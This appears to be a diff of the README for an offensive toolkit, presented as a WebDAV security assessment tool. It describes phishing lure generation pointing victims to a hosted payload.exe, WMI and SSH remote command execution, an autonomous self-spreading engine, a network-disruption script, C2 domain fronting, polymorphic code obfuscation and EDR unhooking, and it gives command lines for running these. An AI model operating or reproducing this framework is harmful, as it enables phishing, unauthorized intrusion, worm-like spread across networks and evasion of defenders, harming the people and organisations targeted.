@@ -17,27 +17,24 @@ The Enhanced WebDAV Security Assessment Tool (EWT) is a Python-based utility des
 
 ### LureCraft: Initial Access & Post-Exploitation
 *   **OSINT-Driven Lure Generation**: `lure_generator.py` creates personalized phishing lures from CSV input. It generates `.url` files and accompanying email templates to entice targets.
-    *   **`.url` Files**: These files, when clicked, can point to payloads hosted on the WebDAV server, facilitating initial access.
+*   **Remote Command Execution**:
+    *   **Windows (WMI)**: `wmi_exec.py` provides a stealthy method for remote command execution on Windows hosts using WMI.
+    *   **Linux (SSH)**: `ssh_exec.py` enables remote command execution and file transfer to Linux hosts over SSH.
 *   **Stealthy Lateral Movement**:
-    *   **WMI-Based Execution**: `wmi_exec.py` provides a stealthy method for remote command execution on Windows hosts using WMI, inspired by impacket's `wmiexec.py`. This technique avoids writing files to the target's main disk by retrieving command output via a temporary SMB share.
-    *   **Autonomous Spreading Engine**: `spreading_engine.py` enables autonomous lateral movement. It uses a "chain reaction" model, initiating new network scans from each newly compromised host to discover and compromise further targets.
+    *   **Autonomous Spreading Engine**: `spreading_engine.py` enables autonomous lateral movement by scanning for and compromising new targets.
+    *   **Network Disruption**: Includes the `netreset_dynamic.sh` script to reconfigure network settings on Debian/Ubuntu targets, potentially for persistence or to disrupt monitoring.
 *   **Windows Privilege Escalation (Vertical Movement)**:
-    *   **Snare Module**: `LureCraft/snare/snare.py` is a post-exploitation module that performs a variety of local privilege escalation checks on Windows systems, including:
-        *   Weak service permissions.
-        *   Unquoted service paths.
-        *   Insecure service executable permissions.
-        *   Stored credentials in configuration files.
-        *   Writable startup applications.
+    *   **Snare Module**: `LureCraft/snare/snare.py` performs a variety of local privilege escalation checks on Windows systems.
 
 ### Advanced Features
 *   **C2 Obfuscation & Hardening**: The WebDAV server can spoof its `Server` header and use TLS/SSL to protect C2 communications.
-*   **Polymorphic C2 Infrastructure**: Includes modules for C2 domain fronting and a polymorphic engine to obfuscate C/C++ source code with techniques like control-flow flattening and parasitic code injection.
+*   **Polymorphic C2 Infrastructure**: Includes modules for C2 domain fronting and a polymorphic engine to obfuscate C/C++ source code.
 *   **EDR Evasion**: Features an in-memory EDR unhooking stager (`unhooker.cpp`) and a volatile artifact scrubber (`scrubber.cpp`).
 
 ## Requirements
 
 *   Python 3.8+
-*   External libraries: `requests`, `wsgidav`, `cheroot`, `textual`, `impacket`
+*   External libraries: `requests`, `wsgidav`, `cheroot`, `textual`, `impacket`, `paramiko`
 
 ## Installation
 
@@ -49,20 +46,31 @@ The Enhanced WebDAV Security Assessment Tool (EWT) is a Python-based utility des
 
 ## Usage
 
-### `ewt_cli.py` (Core EWT Functionality)
+### Remote Command Execution (`ewt_cli.py remote`)
 
-The `ewt_cli.py` script is the entry point for WebDAV security testing.
+Execute commands on remote targets.
 
+**Execute a command on Windows:**
 ```bash
-python ewt_cli.py --help
+python ewt_cli.py remote exec --os windows --target <TARGET_IP> --user <USER> --password <PASSWORD> "whoami"
 ```
 
-**Example: Running a single WebDAV test**
+**Execute a command on Linux:**
 ```bash
-python ewt_cli.py test --url <TARGET_URL> --test svg/basic
+python ewt_cli.py remote exec --os linux --target <TARGET_IP> --user <USER> --key-file /path/to/id_rsa "uname -a"
 ```
 
-### `LureCraft/lure_generator.py`
+**Deploy the network reset script on a Linux target (dry run):**
+```bash
+python ewt_cli.py remote deploy-netreset --target <TARGET_IP> --user <USER> --password <PASSWORD>
+```
+
+**Apply the network reset script on a Linux target:**
+```bash
+python ewt_cli.py remote deploy-netreset --target <TARGET_IP> --user <USER> --password <PASSWORD> --apply
+```
+
+### Lure Generation (`LureCraft/lure_generator.py`)
 
 Generate phishing lures from a CSV file of targets.
 
@@ -70,15 +78,7 @@ Generate phishing lures from a CSV file of targets.
 python LureCraft/lure_generator.py --input-file targets.csv --payload-url "http://<YOUR_WEBDAV_SERVER>/payload.exe" --template performance_review --output-dir ./lures
 ```
 
-### `wmi_exec.py` (Lateral Movement)
-
-Execute commands on a remote host using WMI.
-
-```bash
-python wmi_exec.py <TARGET_IP> -u <DOMAIN\\USER> -p <PASSWORD> "whoami"
-```
-
-### `LureCraft/snare/snare.py` (Privilege Escalation)
+### Privilege Escalation (`LureCraft/snare/snare.py`)
 
 Run privilege escalation checks on a Windows host.
 
@@ -93,7 +93,6 @@ The tool includes an interactive TUI. To run it:
 ```bash
 python ewt_tui.py
 ```
-The TUI provides access to most of the same features as the CLI, including a network map visualization for tracking lateral movement.
 
 ## Disclaimer
 
